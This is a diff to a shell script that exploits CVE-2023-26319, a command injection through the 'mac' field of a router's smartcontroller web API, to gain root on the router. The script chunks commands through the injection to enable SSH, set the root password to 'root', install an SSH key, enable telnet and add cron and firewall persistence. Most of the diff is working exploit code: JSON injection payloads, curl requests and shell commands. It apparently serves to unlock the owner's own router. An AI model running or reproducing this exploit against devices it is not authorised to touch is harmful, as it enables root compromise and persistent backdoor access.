@@ -20,10 +20,12 @@
 #        request_smartcontroller endpoint passes the `mac` field unsanitised
 #        into a 100-byte sprintf() → system() call.  By injecting `;CMD;`, CMD
 #        runs as root — up to ~20 chars per call.
-#     4. Write the SSH-enable + key-install script to /tmp/e in 2-char chunks
-#        via repeated `echo -n "XX">>/tmp/e` injection calls (three HTTP
-#        requests each: scene_setting, scene_start_by_crontab, scene_delete).
-#     5. Execute the script. Then, once SSH is open, install ssh_patch.sh
+#     4. Activate the smartcontroller scene executor (set_sys_time API → NTP
+#        event wakes the daemon) and verify it runs commands (date -s probe).
+#     5. Write each SSH command to /tmp/e in chunks via repeated injection
+#        calls (three HTTP each: scene_setting, scene_start_by_crontab,
+#        scene_delete), chmod +x, sh — one command group at a time.
+#     6. Once SSH is open, install ssh_patch.sh
 #        + cron + firewall hook over the now-available SSH connection.
 #
 #     Override WEB_PASSWORD if your web-UI password differs from the factory
@@ -91,7 +93,11 @@ PUBKEY="$(cat "$PUBKEY_FILE")"
 web_open_ssh() {
   say "Telnet port 23 is closed; trying web exploit (CVE-2023-26319)..."
 
-  # SHA1 hash: Linux (sha1sum) or macOS (shasum).
+  # Hash helpers: Linux (sha1sum/sha256sum) or macOS (shasum). The router's own
+  # login JS picks the algorithm from init_info's "newEncryptMode": 1 → SHA256,
+  # anything else → SHA1. It also sends the hash in a field called "password"
+  # with logtype=2 (NOT "logData"), matching the stock web UI exactly — that is
+  # the only shape the firmware accepts (CB0401V2 / ROM 3.x uses SHA256).
   if command -v sha1sum >/dev/null 2>&1; then
     _sha1() { sha1sum | awk '{print $1}'; }
   elif command -v shasum >/dev/null 2>&1; then
@@ -99,6 +105,18 @@ web_open_ssh() {
   else
     die "sha1sum or shasum is required for the web login (not found)."
   fi
+  if command -v sha256sum >/dev/null 2>&1; then
+    _sha256() { sha256sum | awk '{print $1}'; }
+  elif command -v shasum >/dev/null 2>&1; then
+    _sha256() { shasum -a 256 | awk '{print $1}'; }
+  else
+    die "sha256sum or shasum is required for the web login (not found)."
+  fi
+  # newEncryptMode comes from the init_info already fetched at startup.
+  case "$INFO_JSON" in
+    *'"newEncryptMode":1'*) _hash() { _sha256; } ;;
+    *)                      _hash() { _sha1; }   ;;
+  esac
 
   # Escape \ and " for safe embedding in a JSON string value.
   _json_escape() { printf '%s' "$1" | sed 's/\\/\\\\/g; s/"/\\"/g'; }
@@ -115,12 +133,13 @@ web_open_ssh() {
   _ts=$(date +%s)
   _rnd=$(( RANDOM % 10000 ))
   _nonce="0_${_did}_${_ts}_${_rnd}"
-  _account=$(printf '%s%s' "$WEB_PASSWORD" "$_key" | _sha1)
-  _logdata=$(printf '%s%s' "$_nonce" "$_account"   | _sha1)
+  _account=$(printf '%s%s' "$WEB_PASSWORD" "$_key" | _hash)
+  _logdata=$(printf '%s%s' "$_nonce" "$_account"   | _hash)
   _resp=$(curl -s -m 10 -X POST \
     "http://$ROUTER_IP/cgi-bin/luci/api/xqsystem/login" \
     --data-urlencode "username=admin" \
-    --data-urlencode "logData=$_logdata" \
+    --data-urlencode "password=$_logdata" \
+    --data-urlencode "logtype=2" \
     --data-urlencode "nonce=$_nonce")
   _stok=$(printf '%s' "$_resp" | grep -o '"token":"[^"]*"' | head -1 | sed 's/.*"token":"//;s/".*//')
   if [ -z "$_stok" ]; then
@@ -128,7 +147,7 @@ web_open_ssh() {
     # 401 / "not auth" without the lockout means the password simply doesn't
     # match, i.e. the web admin password on the router is not the derived
     # default any more (changed through the stock UI or through Mi Home).
-    _hint='The web admin password on this router is not the derived default.'
+    _hint='The router rejected that web admin password (the one you type at the stock UI).'
     if echo "$_resp" | grep -q 'authsss\|remain_count'; then
       _hint="$_hint The router also started rate-limiting login attempts; wait a few minutes before trying again."
     fi
@@ -144,64 +163,77 @@ Raw response from the router: $_resp"
   fi
   say "Logged in."
 
-  _url="http://$ROUTER_IP/cgi-bin/luci/;stok=${_stok}/api/xqsmarthome/request_smartcontroller"
+  # --- SmartController injection (xmir connect5.py style) ----------------------
+  # sc_inject.py handles: login, SC activation, reset_scenes, chunked writes
+  # for long commands (exec_cmd), and direct tiny_exec for short ones.
+  _sc_inject="$(cd "$(dirname "$0")" && pwd)/sc_inject.py"
+  _python=""
+  for _p in "$HOME/claude-skills/deps/py/bin/python" python3 python; do
+    command -v "$_p" >/dev/null 2>&1 && "$_p" -c "import requests" 2>/dev/null && { _python="$_p"; break; }
+  done
+  [ -n "$_python" ] || die "Python 3 with 'requests' library is required for SmartController exploit."
+  [ -f "$_sc_inject" ] || die "sc_inject.py not found at $_sc_inject"
 
-  # --- Execute a short command via SmartController mac injection ---------------
-  # Three HTTP requests per call: scene_setting (creates the scene + injects
-  # our command), scene_start_by_crontab (triggers it immediately), scene_delete
-  # (cleans up). This follows xmir-patcher's connect5.py implementation exactly.
-  _tiny_exec() {
-    local _cmd="$1" _r _id _jc
-    _jc=$(_json_escape "$_cmd")
-    _r=$(curl -s -m 8 -X POST "$_url" \
-      -H 'Content-Type: application/json' \
-      -d "{\"command\":\"scene_setting\",\"action_list\":[{\"thirdParty\":\"xmrouter\",\"payload\":{\"command\":\"wan_block\",\"mac\":\";${_jc};\"}}],\"launch\":{\"timer\":{\"time\":\"23:59\",\"repeat\":\"0\",\"enabled\":true}}}")
-    _id=$(printf '%s' "$_r" | grep -o '"id":[0-9]*' | head -1 | sed 's/"id"://')
-    [ -n "$_id" ] || { printf 'WARN: injection failed for: %s\n' "$_cmd" >&2; return 1; }
-    curl -s -m 8 -X POST "$_url" -H 'Content-Type: application/json' \
-      -d "{\"command\":\"scene_start_by_crontab\",\"id\":${_id}}" >/dev/null
-    sleep 0.5
-    curl -s -m 8 -X POST "$_url" -H 'Content-Type: application/json' \
-      -d "{\"command\":\"scene_delete\",\"id\":${_id}}" >/dev/null
-  }
+  say "Unlocking dropbear..."
+  "$_python" "$_sc_inject" "$ROUTER_IP" "$WEB_PASSWORD" \
+    "sed -i s/release/x/g /e*/i*/dr*"
+  say "Enabling SSH..."
+  "$_python" "$_sc_inject" "$ROUTER_IP" "$WEB_PASSWORD" \
+    "nvram set ssh_en=1" \
+    "nvram commit" \
+    "/etc/i*/dr* enable" \
+    "/etc/i*/dr* restart"
+  say "Setting root password..."
+  "$_python" "$_sc_inject" "$ROUTER_IP" "$WEB_PASSWORD" \
+    "echo root >/tmp/x" \
+    "echo root >>/tmp/x" \
+    "passwd root </tmp/x"
+  sleep 5
 
-  # Write a script to /tmp/e in 2-char chunks then execute it.
-  # Max command length per injection call is ~20 chars; `echo -n "XX">>/tmp/e`
-  # is exactly 20, so we write two characters of content per call.
-  _exec_on_router() {
-    local _s="$1" _i=0 _n _c
-    _n=${#_s}
-    _tiny_exec "rm -f /tmp/e" || true
-    say "Writing ${_n}-char script via injection ($(( (_n+1)/2 )) calls × 3 HTTP requests each)..."
-    while [ $_i -lt $_n ]; do
-      _c="${_s:$_i:2}"
-      _tiny_exec "echo -n \"${_c}\">>/tmp/e"
-      _i=$(( _i + 2 ))
-    done
-    say "Executing /tmp/e on the router..."
-    _tiny_exec "sh /tmp/e"
-    _tiny_exec "rm -f /tmp/e" || true
-  }
-
-  # Bootstrap script written through the injection.
-  # Design constraints: no double-quote chars (would break the echo injection
-  # syntax); uses unquoted `echo` for the SSH key line (SSH key chars — base64
-  # A-Za-z0-9+/= plus the ssh-ed25519 prefix and comment — are not glob-special
-  # so unquoted echo is safe and outputs them space-separated correctly).
-  _script="mkdir -p /etc/dropbear;nvram set ssh_en=1;nvram commit;sed -i s/release/XXXXXX/g /etc/init.d/dropbear;/etc/init.d/dropbear enable;/etc/init.d/dropbear restart;echo ${PUBKEY}>>/etc/dropbear/authorized_keys;chmod 600 /etc/dropbear/authorized_keys"
-
-  _exec_on_router "$_script"
-
-  say "Waiting for dropbear to start..."
-  sleep 4
-
-  # --- Install persistence via the now-open SSH connection --------------------
+  # --- Connect via SSH (password "root", set by SC above) --------------------
   _priv="${PUBKEY_FILE%.pub}"
   _sshopts=(-o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa \
-            -o StrictHostKeyChecking=no -o ConnectTimeout=8)
+            -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8)
 
+  _askpass_f=$(mktemp "${TMPDIR:-/tmp}/cpebox_askpass.XXXXXX")
+  printf '#!/bin/sh\nprintf "%%s" "root"\n' > "$_askpass_f"
+  chmod +x "$_askpass_f"
+  _ssh_pass() {
+    SSH_ASKPASS="$_askpass_f" SSH_ASKPASS_REQUIRE=force \
+      ssh "${_sshopts[@]}" -o PubkeyAuthentication=no "root@$ROUTER_IP" "$@"
+  }
+
+  say "Waiting for SSH port..."
+  for _i in $(seq 1 10); do
+    nc -z -w 2 "$ROUTER_IP" 22 2>/dev/null && break
+    sleep 2
+  done
+
+  if ! _ssh_pass true 2>/dev/null; then
+    if ! ssh "${_sshopts[@]}" -i "$_priv" "root@$ROUTER_IP" true 2>/dev/null; then
+      rm -f "$_askpass_f"
+      die "SSH did not open after the exploit."
+    fi
+  fi
+
+  say "SSH is up — installing permanent config via SSH..."
+  _ssh_pass sh <<UNLOCK_EOF
+sed -i 's/release/XXXXXX/g' /etc/init.d/dropbear
+nvram set ssh_en=1
+nvram set telnet_en=1
+nvram commit
+/etc/init.d/dropbear enable
+mkdir -p /etc/dropbear
+echo '${PUBKEY}' >> /etc/dropbear/authorized_keys
+chmod 600 /etc/dropbear/authorized_keys
+/etc/init.d/dropbear restart
+UNLOCK_EOF
+
+  # Verify pubkey auth works now
+  sleep 2
+  rm -f "$_askpass_f"
   if ! ssh "${_sshopts[@]}" -i "$_priv" "root@$ROUTER_IP" true 2>/dev/null; then
-    die "SSH did not open after the exploit. CVE-2023-26319 may be patched on this firmware (try xmir-patcher instead)."
+    die "Pubkey auth failed after permanent setup."
   fi
 
   say "SSH is up. Installing persistence (ssh_patch.sh + cron + firewall hook) via SSH..."
